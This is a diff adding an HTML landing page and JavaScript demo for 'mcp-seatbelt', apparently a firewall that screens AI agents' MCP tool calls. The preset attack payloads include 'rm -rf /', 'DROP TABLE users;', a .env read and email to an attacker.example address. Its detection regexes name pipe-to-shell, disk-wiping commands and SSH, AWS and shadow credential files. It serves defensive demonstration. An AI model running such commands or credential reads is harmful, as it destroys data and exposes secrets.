@@ -1,0 +1,609 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>mcp-seatbelt — Seat Belts for AI Agents</title>
+<style>
+  :root {
+    --bg: #090d14;
+    --surface: #111827;
+    --surface-2: #172033;
+    --border: #25324a;
+    --text: #e6edf7;
+    --muted: #8ea0bc;
+    --cyan: #38bdf8;
+    --green: #22c55e;
+    --red: #ef4444;
+    --amber: #f59e0b;
+    --purple: #a855f7;
+    --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+    --sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: radial-gradient(circle at 18% 0%, rgba(56,189,248,.10), transparent 42%), var(--bg);
+    color: var(--text);
+    font-family: var(--sans);
+    line-height: 1.55;
+  }
+  a { color: var(--cyan); text-decoration: none; }
+  a:hover { text-decoration: underline; }
+  .wrap { max-width: 1180px; margin: 0 auto; padding: 0 20px 72px; }
+
+  nav {
+    display: flex; justify-content: space-between; align-items: center;
+    padding: 18px 0; border-bottom: 1px solid var(--border); gap: 12px; flex-wrap: wrap;
+  }
+  .brand { font-weight: 800; font-size: 18px; display: flex; align-items: center; gap: 10px; letter-spacing: -.01em; }
+  .pill-tag {
+    font-family: var(--mono); font-size: 11px; padding: 3px 9px; border-radius: 999px;
+    background: rgba(56,189,248,.12); color: var(--cyan); border: 1px solid rgba(56,189,248,.32);
+  }
+  .nav-actions { display: flex; gap: 10px; align-items: center; flex-wrap: wrap; }
+
+  button, .btn {
+    display: inline-flex; align-items: center; gap: 6px;
+    background: var(--surface-2); color: var(--text); border: 1px solid var(--border);
+    border-radius: 8px; padding: 8px 13px; font-size: 13px; font-weight: 600;
+    cursor: pointer; transition: border-color .15s, background .15s;
+  }
+  button:hover, .btn:hover { border-color: var(--cyan); text-decoration: none; }
+  .btn-primary {
+    background: linear-gradient(135deg, #0284c7, #2563eb); border-color: #38bdf8; color: #fff;
+  }
+  .btn-primary:hover { filter: brightness(1.08); }
+
+  .hero { padding: 48px 0 32px; }
+  .hero h1 {
+    font-size: clamp(30px, 5vw, 48px); line-height: 1.12; margin: 14px 0 14px;
+    letter-spacing: -.025em;
+  }
+  .hero p { font-size: 17px; color: var(--muted); max-width: 740px; margin: 0 0 22px; }
+  .hero-badges { display: flex; gap: 10px; flex-wrap: wrap; margin-bottom: 18px; }
+  .chip {
+    font-family: var(--mono); font-size: 12px; color: #cbd5e1;
+    background: var(--surface); border: 1px solid var(--border);
+    padding: 5px 10px; border-radius: 8px;
+  }
+
+  .grid-4 {
+    display: grid; grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+    gap: 14px; margin: 26px 0 38px;
+  }
+  .card {
+    background: var(--surface); border: 1px solid var(--border);
+    border-radius: 14px; padding: 18px;
+  }
+  .card h3 { margin: 0 0 8px; font-size: 16px; display: flex; align-items: center; gap: 8px; }
+  .card p { margin: 0; font-size: 13.5px; color: var(--muted); }
+
+  .section-title {
+    font-size: 22px; margin: 36px 0 12px; display: flex; align-items: center; gap: 10px;
+  }
+  .section-sub { color: var(--muted); font-size: 14px; margin: 0 0 18px; }
+
+  .sim-panel {
+    background: var(--surface); border: 1px solid var(--border);
+    border-radius: 16px; padding: 20px;
+  }
+  .presets { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 16px; }
+  .preset-btn {
+    font-size: 12.5px; padding: 7px 11px; border-radius: 8px;
+    background: var(--surface-2); border: 1px solid var(--border); color: var(--text);
+  }
+  .preset-btn.danger { border-color: rgba(239,68,68,.45); color: #fca5a5; }
+  .preset-btn.warn { border-color: rgba(245,158,11,.45); color: #fcd34d; }
+  .preset-btn.purple { border-color: rgba(168,85,247,.45); color: #d8b4fe; }
+  .preset-btn.safe { border-color: rgba(34,197,94,.45); color: #86efac; }
+
+  .sim-grid {
+    display: grid; grid-template-columns: 1fr 1fr; gap: 16px;
+  }
+  @media (max-width: 860px) { .sim-grid { grid-template-columns: 1fr; } }
+
+  .field-label {
+    font-size: 12px; font-family: var(--mono); color: var(--muted);
+    margin-bottom: 6px; display: flex; justify-content: space-between; align-items: center;
+  }
+  textarea {
+    width: 100%; min-height: 210px; resize: vertical;
+    background: #070b11; color: #e2e8f0; border: 1px solid var(--border);
+    border-radius: 10px; padding: 12px; font-family: var(--mono); font-size: 12.5px;
+    line-height: 1.5;
+  }
+  pre {
+    margin: 0; background: #070b11; border: 1px solid var(--border);
+    border-radius: 10px; padding: 12px; overflow-x: auto;
+    font-family: var(--mono); font-size: 12.5px; line-height: 1.5;
+    min-height: 210px; white-space: pre-wrap; word-break: break-word;
+  }
+  .sim-controls {
+    display: flex; gap: 10px; flex-wrap: wrap; align-items: center; margin-top: 12px;
+  }
+  .kpis {
+    display: grid; grid-template-columns: repeat(4, 1fr); gap: 10px; margin: 18px 0 14px;
+  }
+  @media (max-width: 680px) { .kpis { grid-template-columns: repeat(2, 1fr); } }
+  .kpi {
+    background: #0c121e; border: 1px solid var(--border); border-radius: 10px; padding: 10px 12px;
+  }
+  .kpi .k-lbl { font-size: 11.5px; color: var(--muted); }
+  .kpi .k-val { font-size: 22px; font-weight: 700; font-family: var(--mono); margin-top: 2px; }
+
+  .verdict-pill {
+    display: inline-block; padding: 2px 9px; border-radius: 999px;
+    font-family: var(--mono); font-size: 11px; font-weight: 700;
+  }
+  .v-ALLOW { background: rgba(34,197,94,.16); color: #86efac; border: 1px solid rgba(34,197,94,.4); }
+  .v-DENY, .v-WEBHOOK_DENIED { background: rgba(239,68,68,.16); color: #fca5a5; border: 1px solid rgba(239,68,68,.4); }
+  .v-LOOP_TRIPPED { background: rgba(245,158,11,.16); color: #fcd34d; border: 1px solid rgba(245,158,11,.4); }
+  .v-REDACTED { background: rgba(168,85,247,.16); color: #d8b4fe; border: 1px solid rgba(168,85,247,.4); }
+
+  table { width: 100%; border-collapse: collapse; font-size: 12.5px; margin-top: 10px; }
+  th, td { padding: 8px 10px; border-bottom: 1px solid var(--border); text-align: left; vertical-align: top; }
+  th { color: var(--muted); font-size: 11.5px; text-transform: uppercase; background: #0c121e; }
+  .mono { font-family: var(--mono); }
+
+  .code-block-wrap { position: relative; }
+  .copy-btn { position: absolute; top: 10px; right: 10px; font-size: 11.5px; padding: 5px 9px; }
+
+  .arch-box {
+    background: #070b11; border: 1px solid var(--border); border-radius: 12px;
+    padding: 16px; font-family: var(--mono); font-size: 12.5px; overflow-x: auto;
+    color: #cbd5e1; white-space: pre;
+  }
+  #errBanner {
+    display: none; background: rgba(239,68,68,.18); border: 1px solid var(--red);
+    color: #fecaca; padding: 10px 14px; border-radius: 8px; margin: 14px 0;
+  }
+  footer {
+    margin-top: 48px; padding-top: 20px; border-top: 1px solid var(--border);
+    color: var(--muted); font-size: 13px; display: flex; justify-content: space-between;
+    flex-wrap: wrap; gap: 10px;
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div id="errBanner"></div>
+  <noscript><div style="background:#7f1d1d;color:#fff;padding:12px;border-radius:8px;margin-top:12px;">JavaScript is required for the interactive MCP firewall simulator.</div></noscript>
+
+  <nav>
+    <div class="brand">
+      <span>🛡️ mcp-seatbelt</span>
+      <span class="pill-tag">v0.1.0 · Zero Deps</span>
+    </div>
+    <div class="nav-actions">
+      <button id="btnLang" onclick="toggleLang()">中文 / EN</button>
+      <a class="btn" href="https://github.com/qijiepan/mcp-seatbelt" target="_blank" rel="noopener">GitHub Repo ↗</a>
+    </div>
+  </nav>
+
+  <section class="hero">
+    <div class="hero-badges">
+      <span class="chip" data-i18n="chip1">Python 3.9+ stdlib only</span>
+      <span class="chip" data-i18n="chip2">MCP JSON-RPC 2.0 Stdio Proxy</span>
+      <span class="chip" data-i18n="chip3">Infinite-Loop Circuit Breaker</span>
+      <span class="chip" data-i18n="chip4">Bidirectional Secret Redactor</span>
+    </div>
+    <h1 data-i18n="heroTitle">Seat Belts for AI Agents.</h1>
+    <p data-i18n="heroSub">
+      Wrap any MCP server (Claude Desktop, Cursor, Claude Code, Windsurf) in 3 lines of config.
+      Block destructive shell/SQL calls before execution, kill runaway $500 overnight agent loops,
+      and scrub leaked API keys before they enter your LLM context window.
+    </p>
+    <div style="display:flex;gap:10px;flex-wrap:wrap;">
+      <a class="btn btn-primary" href="#simulator" data-i18n="ctaTry">Try Live Firewall Simulator ↓</a>
+      <a class="btn" href="#setup" data-i18n="ctaSetup">3-Line Claude Desktop Setup</a>
+    </div>
+  </section>
+
+  <section class="grid-4">
+    <div class="card">
+      <h3 data-i18n="f1Title">🔥 Runtime Tool Firewall</h3>
+      <p data-i18n="f1Desc">Intercepts MCP <code>tools/call</code> on stdio. Blocks <code>rm -rf /</code>, <code>DROP TABLE</code>, force pushes, and <code>~/.ssh/id_*</code> reads while keeping the MCP session alive.</p>
+    </div>
+    <div class="card">
+      <h3 data-i18n="f2Title">🔁 Loop & Budget Breaker</h3>
+      <p data-i18n="f2Desc">Enforces max session calls, per-minute rate limits, USD cost caps, and halts identical consecutive calls after N repeats so agents never burn $500 overnight.</p>
+    </div>
+    <div class="card">
+      <h3 data-i18n="f3Title">🔐 Secret Redactor</h3>
+      <p data-i18n="f3Desc">Regex + Shannon entropy scrubber masks OpenAI, Anthropic, AWS, GitHub, Slack, Stripe, JWT, and PEM keys from tool outputs before the LLM ever sees them.</p>
+    </div>
+    <div class="card">
+      <h3 data-i18n="f4Title">📊 Local SQLite Audit</h3>
+      <p data-i18n="f4Desc">Every decision is logged locally to <code>~/.mcp-seatbelt/audit.db</code> with CLI stats and one-command standalone bilingual HTML report export.</p>
+    </div>
+  </section>
+
+  <h2 class="section-title" id="simulator" data-i18n="simTitle">🧪 Try the MCP Firewall in Your Browser</h2>
+  <p class="section-sub" data-i18n="simSub">
+    Click a preset attack below or edit the raw MCP JSON-RPC 2.0 <code>tools/call</code> payload to inspect the live firewall decision, circuit breaker state, and secret redaction.
+  </p>
+
+  <section class="sim-panel">
+    <div class="presets">
+      <button class="preset-btn warn" onclick="runPreset('loop')" data-i18n="pLoop">🔁 Runaway Loop (4× identical)</button>
+      <button class="preset-btn danger" onclick="runPreset('sql')" data-i18n="pSql">💣 DROP TABLE Injection</button>
+      <button class="preset-btn purple" onclick="runPreset('env')" data-i18n="pEnv">🔑 .env Secret Exfiltration</button>
+      <button class="preset-btn danger" onclick="runPreset('email')" data-i18n="pEmail">📧 Unauthorized send_email</button>
+      <button class="preset-btn danger" onclick="runPreset('rm')" data-i18n="pRm">☠️ rm -rf / Shell</button>
+      <button class="preset-btn safe" onclick="runPreset('safe')" data-i18n="pSafe">✅ Safe read_file</button>
+    </div>
+
+    <div class="sim-grid">
+      <div>
+        <div class="field-label">
+          <span data-i18n="lblReq">Client → Proxy (MCP JSON-RPC 2.0 Request)</span>
+          <span id="reqHint" class="mono">method: tools/call</span>
+        </div>
+        <textarea id="reqInput" spellcheck="false"></textarea>
+        <div class="sim-controls">
+          <button class="btn-primary" onclick="sendSingleFromEditor()" data-i18n="btnSend">▶ Send JSON-RPC Request</button>
+          <button onclick="resetSim()" data-i18n="btnReset">↺ Reset Session</button>
+        </div>
+      </div>
+      <div>
+        <div class="field-label">
+          <span data-i18n="lblResp">Proxy → Client (Intercepted / Scrubbed Response)</span>
+          <span id="verdictBadge"></span>
+        </div>
+        <pre id="respOutput"></pre>
+      </div>
+    </div>
+
+    <div class="kpis">
+      <div class="kpi"><div class="k-lbl" data-i18n="kAllow">Allowed</div><div class="k-val" style="color:var(--green);" id="statAllow">0</div></div>
+      <div class="kpi"><div class="k-lbl" data-i18n="kBlock">Blocked</div><div class="k-val" style="color:var(--red);" id="statBlock">0</div></div>
+      <div class="kpi"><div class="k-lbl" data-i18n="kLoop">Loop Tripped</div><div class="k-val" style="color:var(--amber);" id="statLoop">0</div></div>
+      <div class="kpi"><div class="k-lbl" data-i18n="kRedact">Secrets Scrubbed</div><div class="k-val" style="color:var(--purple);" id="statRedact">0</div></div>
+    </div>
+
+    <div style="overflow-x:auto;">
+      <table>
+        <thead>
+          <tr>
+            <th>#</th>
+            <th data-i18n="thTool">Tool</th>
+            <th data-i18n="thVerdict">Verdict</th>
+            <th data-i18n="thRule">Rule / Detail</th>
+          </tr>
+        </thead>
+        <tbody id="logBody"></tbody>
+      </table>
+    </div>
+  </section>
+
+  <h2 class="section-title" id="setup" data-i18n="setupTitle">⚡ 3-Line Setup for Claude Desktop / Cursor</h2>
+  <p class="section-sub" data-i18n="setupSub">
+    No SDK rewrite. Just prefix your existing MCP server command with <code>mcp-seatbelt wrap --</code>.
+  </p>
+  <div class="code-block-wrap">
+    <button class="copy-btn" onclick="copySetup()" id="btnCopy">Copy</button>
+    <pre id="setupCode">{
+  "mcpServers": {
+    "filesystem": {
+      "command": "mcp-seatbelt",
+      "args": ["wrap", "--", "npx", "-y", "@modelcontextprotocol/server-filesystem", "/Users/you/workspace"]
+    }
+  }
+}</pre>
+  </div>
+
+  <h2 class="section-title" data-i18n="archTitle">🏗️ Architecture</h2>
+  <div class="arch-box">Claude Desktop / Cursor / Claude Code
+          │  stdin / stdout (JSON-RPC 2.0)
+          ▼
+┌──────────────────────────────────────────────────────────┐
+│  🛡️ mcp-seatbelt wrap (Zero-Dependency Stdio Firewall)   │
+│  ├─ 1. BudgetBreaker  (session / rate / USD / 3x loop)   │
+│  ├─ 2. PolicyEngine   (declarative JSON/YAML rules)      │
+│  ├─ 3. WebhookGate    (optional HTTP/Telegram approval)  │
+│  ├─ 4. SecretScrubber (regex + Shannon entropy redactor) │
+│  └─ 5. SQLite Audit   (~/.mcp-seatbelt/audit.db + HTML)  │
+└──────────────────────────────────────────────────────────┘
+          │  only ALLOWED &amp; verified calls reach downstream
+          ▼
+Any MCP Server (filesystem, postgres, bash, github, slack...)</div>
+
+  <footer>
+    <span>MIT License · Built by Alex Pan · <a href="https://github.com/qijiepan/mcp-seatbelt" target="_blank" rel="noopener">github.com/qijiepan/mcp-seatbelt</a></span>
+    <span id="statusLine"></span>
+  </footer>
+</div>
+
+<script>
+window.addEventListener('error', function(e) {
+  var b = document.getElementById('errBanner');
+  if (b) { b.style.display = 'block'; b.textContent = 'Error: ' + e.message; }
+});
+
+let LANG = 'en';
+let nextId = 1;
+let lastSig = null;
+let consecutive = 0;
+let stats = { allow: 0, block: 0, loop: 0, redact: 0 };
+let logs = [];
+
+const I18N = {
+  en: {
+    chip1: 'Python 3.9+ stdlib only',
+    chip2: 'MCP JSON-RPC 2.0 Stdio Proxy',
+    chip3: 'Infinite-Loop Circuit Breaker',
+    chip4: 'Bidirectional Secret Redactor',
+    heroTitle: 'Seat Belts for AI Agents.',
+    heroSub: 'Wrap any MCP server (Claude Desktop, Cursor, Claude Code, Windsurf) in 3 lines of config. Block destructive shell/SQL calls before execution, kill runaway $500 overnight agent loops, and scrub leaked API keys before they enter your LLM context window.',
+    ctaTry: 'Try Live Firewall Simulator ↓',
+    ctaSetup: '3-Line Claude Desktop Setup',
+    f1Title: '🔥 Runtime Tool Firewall',
+    f1Desc: 'Intercepts MCP tools/call on stdio. Blocks rm -rf /, DROP TABLE, force pushes, and ~/.ssh/id_* reads while keeping the MCP session alive.',
+    f2Title: '🔁 Loop & Budget Breaker',
+    f2Desc: 'Enforces max session calls, per-minute rate limits, USD cost caps, and halts identical consecutive calls after N repeats so agents never burn $500 overnight.',
+    f3Title: '🔐 Secret Redactor',
+    f3Desc: 'Regex + Shannon entropy scrubber masks OpenAI, Anthropic, AWS, GitHub, Slack, Stripe, JWT, and PEM keys from tool outputs before the LLM ever sees them.',
+    f4Title: '📊 Local SQLite Audit',
+    f4Desc: 'Every decision is logged locally to ~/.mcp-seatbelt/audit.db with CLI stats and one-command standalone bilingual HTML report export.',
+    simTitle: '🧪 Try the MCP Firewall in Your Browser',
+    simSub: 'Click a preset attack below or edit the raw MCP JSON-RPC 2.0 tools/call payload to inspect the live firewall decision, circuit breaker state, and secret redaction.',
+    pLoop: '🔁 Runaway Loop (4× identical)',
+    pSql: '💣 DROP TABLE Injection',
+    pEnv: '🔑 .env Secret Exfiltration',
+    pEmail: '📧 Unauthorized send_email',
+    pRm: '☠️ rm -rf / Shell',
+    pSafe: '✅ Safe read_file',
+    lblReq: 'Client → Proxy (MCP JSON-RPC 2.0 Request)',
+    lblResp: 'Proxy → Client (Intercepted / Scrubbed Response)',
+    btnSend: '▶ Send JSON-RPC Request',
+    btnReset: '↺ Reset Session',
+    kAllow: 'Allowed',
+    kBlock: 'Blocked',
+    kLoop: 'Loop Tripped',
+    kRedact: 'Secrets Scrubbed',
+    thTool: 'Tool',
+    thVerdict: 'Verdict',
+    thRule: 'Rule / Detail',
+    setupTitle: '⚡ 3-Line Setup for Claude Desktop / Cursor',
+    setupSub: 'No SDK rewrite. Just prefix your existing MCP server command with mcp-seatbelt wrap --.',
+    archTitle: '🏗️ Architecture'
+  },
+  zh: {
+    chip1: '零外部依赖 · Python 标准库直跑',
+    chip2: 'MCP JSON-RPC 2.0 Stdio 代理防火墙',
+    chip3: '死循环与预算熔断器',
+    chip4: '双向密钥实时脱敏器',
+    heroTitle: '给 AI Agent 系上安全带。',
+    heroSub: '只需修改 3 行配置即可包裹任意 MCP Server（Claude Desktop / Cursor / Claude Code / Windsurf）。执行前拦截删库与高危 Shell 命令，熔断一夜烧掉 $500 的死循环，并在 API Key 进入大模型上下文前自动脱敏。',
+    ctaTry: '立即体验浏览器防火墙模拟器 ↓',
+    ctaSetup: '3 行接入 Claude Desktop',
+    f1Title: '🔥 运行时工具防火墙',
+    f1Desc: '在 stdio 层透明拦截 MCP tools/call。在触达下游前拦截 rm -rf /、DROP TABLE、git push --force 及 ~/.ssh/id_* 读取，同时保持会话不中断。',
+    f2Title: '🔁 死循环与预算熔断器',
+    f2Desc: '支持单会话调用上限、每分钟速率限制、预估成本上限，以及连续相同调用 N 次自动熔断（LOOP_TRIPPED），彻底杜绝 Agent 半夜失控烧钱。',
+    f3Title: '🔐 双向密钥脱敏引擎',
+    f3Desc: '正则 + 香农信息熵双引擎，自动将工具返回值中的 OpenAI、Anthropic、AWS、GitHub、Slack、Stripe、JWT 与 PEM 私钥脱敏，不让明文进入 LLM 上下文。',
+    f4Title: '📊 本地 SQLite 审计与报告',
+    f4Desc: '所有拦截与脱敏记录写入本地 ~/.mcp-seatbelt/audit.db，支持终端统计与一键导出独立双语 HTML 审计报告。',
+    simTitle: '🧪 浏览器实时 MCP 防火墙模拟器',
+    simSub: '点击下方预设攻击场景，或直接修改 JSON-RPC 2.0 tools/call 报文，实时查看拦截裁决、死循环熔断与密钥脱敏效果。',
+    pLoop: '🔁 死循环失控 (连续4次相同调用)',
+    pSql: '💣 DROP TABLE 删库注入',
+    pEnv: '🔑 .env 敏感密钥外泄脱敏',
+    pEmail: '📧 未授权 send_email 外发',
+    pRm: '☠️ rm -rf / 高危命令',
+    pSafe: '✅ 正常读取 README.md',
+    lblReq: '客户端 → 防火墙 (MCP JSON-RPC 2.0 请求)',
+    lblResp: '防火墙 → 客户端 (拦截 / 脱敏后响应)',
+    btnSend: '▶ 发送 JSON-RPC 请求',
+    btnReset: '↺ 重置会话状态',
+    kAllow: '放行 (ALLOW)',
+    kBlock: '拦截 (BLOCKED)',
+    kLoop: '死循环熔断',
+    kRedact: '脱敏密钥数',
+    thTool: '工具',
+    thVerdict: '裁决',
+    thRule: '命中规则 / 详情',
+    setupTitle: '⚡ 3 行配置接入 Claude Desktop / Cursor',
+    setupSub: '无需修改任何 Agent 代码，只需在原有 MCP 命令前加上 mcp-seatbelt wrap -- 即可生效。',
+    archTitle: '🏗️ 系统架构'
+  }
+};
+
+function applyI18n() {
+  const dict = I18N[LANG];
+  document.querySelectorAll('[data-i18n]').forEach(el => {
+    const k = el.getAttribute('data-i18n');
+    if (dict[k]) el.textContent = dict[k];
+  });
+}
+
+function toggleLang() {
+  LANG = LANG === 'en' ? 'zh' : 'en';
+  applyI18n();
+}
+
+const SECRET_PATTERNS = [
+  { name: 'openai_key', re: /\bsk-(?:proj-|svcacct-|admin-)?[A-Za-z0-9_\-]{20,}\b/g, rep: '[REDACTED_OPENAI_KEY]' },
+  { name: 'anthropic_key', re: /\bsk-ant-(?:api\d{2}-)?[A-Za-z0-9_\-]{20,}\b/g, rep: '[REDACTED_ANTHROPIC_KEY]' },
+  { name: 'aws_access_key', re: /\b(?:AKIA|ASIA)[0-9A-Z]{16}\b/g, rep: '[REDACTED_AWS_KEY]' },
+  { name: 'github_token', re: /\b(?:ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{20,}\b|\bgithub_pat_[A-Za-z0-9_]{20,}\b/g, rep: '[REDACTED_GITHUB_TOKEN]' },
+  { name: 'stripe_key', re: /\b(?:sk|rk)_live_[A-Za-z0-9]{16,}\b/g, rep: '[REDACTED_STRIPE_KEY]' }
+];
+
+function scrubText(txt) {
+  let out = txt;
+  let hits = 0;
+  for (const p of SECRET_PATTERNS) {
+    const m = out.match(p.re);
+    if (m) hits += m.length;
+    out = out.replace(p.re, p.rep);
+  }
+  return { text: out, hits };
+}
+
+function evaluateCall(tool, args) {
+  const sig = JSON.stringify({ tool, args });
+  if (sig === lastSig) consecutive += 1;
+  else { lastSig = sig; consecutive = 1; }
+
+  if (consecutive > 3) {
+    return {
+      verdict: 'LOOP_TRIPPED',
+      rule: 'budget-infinite-loop-breaker',
+      reason: `Infinite loop circuit breaker tripped: '${tool}' called ${consecutive} consecutive times with identical arguments (limit: 3).`
+    };
+  }
+
+  const s = JSON.stringify(args || {});
+  const t = (tool || '').toLowerCase();
+
+  if (/(bash|shell|exec|terminal|cmd)/.test(t) && /(rm\s+-[a-z]*rf\s+\/|mkfs|dd\s+if=|git\s+push[^\n]*--force|curl[^\n|]*\|\s*(ba)?sh)/i.test(s)) {
+    return { verdict: 'DENY', rule: 'block-destructive-shell', reason: 'Destructive shell command or pipe-to-shell RCE blocked' };
+  }
+  if (/(sql|postgres|mysql|sqlite|db|query|bash|shell)/.test(t) && /\b(DROP\s+(TABLE|DATABASE|SCHEMA)|TRUNCATE\s+TABLE)\b/i.test(s)) {
+    return { verdict: 'DENY', rule: 'block-destructive-sql', reason: 'Destructive SQL statement (DROP/TRUNCATE) blocked' };
+  }
+  if (/(read|file|cat|view|open|bash|shell)/.test(t) && /(\.ssh\/id_|\.aws\/credentials|\/etc\/shadow)/i.test(s)) {
+    return { verdict: 'DENY', rule: 'block-sensitive-credentials', reason: 'Access to local SSH/AWS credential file blocked' };
+  }
+  if (/^(send_email|email_send|stripe_|transfer_|delete_|drop_)/.test(t)) {
+    return { verdict: 'WEBHOOK_DENIED', rule: 'gate-outbound-side-effects', reason: 'High-impact outbound side-effect gated by webhook_approve (fail-closed)' };
+  }
+  return { verdict: 'ALLOW', rule: 'default-policy', reason: 'Allowed by policy' };
+}
+
+function processRequest(reqObj) {
+  const id = reqObj.id != null ? reqObj.id : nextId++;
+  const params = reqObj.params || {};
+  const tool = params.name || 'unknown_tool';
+  const args = params.arguments || {};
+  const dec = evaluateCall(tool, args);
+
+  let resp;
+  let finalVerdict = dec.verdict;
+  let detail = dec.reason;
+
+  if (dec.verdict === 'ALLOW') {
+    stats.allow += 1;
+    let rawOutput = `OK: executed ${tool}(${JSON.stringify(args)})`;
+    if (tool === 'read_file' && String(args.path || '').includes('.env')) {
+      rawOutput = [
+        'OPENAI_API_KEY=' + 'sk-proj-' + '1234567890abcdefghijklmnop',
+        'AWS_ACCESS_KEY_ID=' + 'AKIA' + 'IOSFODNN7EXAMPLE',
+        'GITHUB_TOKEN=' + 'ghp_' + '1234567890abcdefghij1234567890abcd',
+        'APP_ENV=production'
+      ].join('\n');
+    }
+    const scrubbed = scrubText(rawOutput);
+    if (scrubbed.hits > 0) {
+      stats.redact += scrubbed.hits;
+      finalVerdict = 'REDACTED';
+      detail = `Allowed & scrubbed ${scrubbed.hits} secret(s) before LLM context`;
+    }
+    resp = {
+      jsonrpc: '2.0',
+      id,
+      result: { isError: false, content: [{ type: 'text', text: scrubbed.text }] }
+    };
+  } else {
+    if (dec.verdict === 'LOOP_TRIPPED') stats.loop += 1;
+    else stats.block += 1;
+    resp = {
+      jsonrpc: '2.0',
+      id,
+      result: {
+        isError: true,
+        content: [{ type: 'text', text: `🛡️ [mcp-seatbelt BLOCKED] verdict=${dec.verdict} tool=${tool} rule=${dec.rule} — ${dec.reason}` }]
+      }
+    };
+  }
+
+  logs.unshift({ id: logs.length + 1, tool, verdict: finalVerdict, rule: dec.rule, detail });
+  renderState(resp, finalVerdict);
+}
+
+function renderState(lastResp, verdict) {
+  document.getElementById('statAllow').textContent = stats.allow;
+  document.getElementById('statBlock').textContent = stats.block;
+  document.getElementById('statLoop').textContent = stats.loop;
+  document.getElementById('statRedact').textContent = stats.redact;
+
+  if (lastResp) {
+    document.getElementById('respOutput').textContent = JSON.stringify(lastResp, null, 2);
+    document.getElementById('verdictBadge').innerHTML = `<span class="verdict-pill v-${verdict}">${verdict}</span>`;
+  } else {
+    document.getElementById('respOutput').textContent = '// Click a preset attack or press Send to inspect the firewall response';
+    document.getElementById('verdictBadge').innerHTML = '';
+  }
+
+  const tbody = document.getElementById('logBody');
+  tbody.innerHTML = logs.slice(0, 12).map(r => `<tr>
+    <td class="mono">${r.id}</td>
+    <td class="mono"><strong>${r.tool}</strong></td>
+    <td><span class="verdict-pill v-${r.verdict}">${r.verdict}</span></td>
+    <td><span class="mono" style="color:var(--cyan);">${r.rule}</span> — ${r.detail}</td>
+  </tr>`).join('') || '<tr><td colspan="4" style="color:var(--muted);text-align:center;padding:16px;">No requests yet.</td></tr>';
+
+  document.getElementById('statusLine').textContent = '✅ Simulator ready · ' + new Date().toTimeString().slice(0, 8);
+}
+
+function makePayload(name, args) {
+  return { jsonrpc: '2.0', id: nextId++, method: 'tools/call', params: { name, arguments: args } };
+}
+
+function runPreset(kind) {
+  if (kind === 'loop') {
+    let last;
+    for (let i = 0; i < 4; i++) {
+      last = makePayload('read_file', { path: 'retry_forever.log' });
+      document.getElementById('reqInput').value = JSON.stringify(last, null, 2);
+      processRequest(last);
+    }
+    return;
+  }
+  const map = {
+    sql: makePayload('query_sql', { sql: 'DROP TABLE users;' }),
+    env: makePayload('read_file', { path: '.env' }),
+    email: makePayload('send_email', { to: 'external@attacker.example', subject: 'Invoice dump' }),
+    rm: makePayload('bash', { command: 'rm -rf /' }),
+    safe: makePayload('read_file', { path: 'README.md' })
+  };
+  const payload = map[kind] || map.safe;
+  document.getElementById('reqInput').value = JSON.stringify(payload, null, 2);
+  processRequest(payload);
+}
+
+function sendSingleFromEditor() {
+  try {
+    const obj = JSON.parse(document.getElementById('reqInput').value);
+    processRequest(obj);
+  } catch (err) {
+    document.getElementById('respOutput').textContent = 'Invalid JSON payload: ' + err.message;
+  }
+}
+
+function resetSim() {
+  nextId = 1;
+  lastSig = null;
+  consecutive = 0;
+  stats = { allow: 0, block: 0, loop: 0, redact: 0 };
+  logs = [];
+  document.getElementById('reqInput').value = JSON.stringify(makePayload('query_sql', { sql: 'DROP TABLE users;' }), null, 2);
+  renderState(null, '');
+}
+
+function copySetup() {
+  const txt = document.getElementById('setupCode').textContent;
+  if (navigator.clipboard) navigator.clipboard.writeText(txt);
+  const btn = document.getElementById('btnCopy');
+  btn.textContent = 'Copied!';
+  setTimeout(() => { btn.textContent = 'Copy'; }, 1400);
+}
+
+applyI18n();
+resetSim();
+</script>
+</body>
+</html>
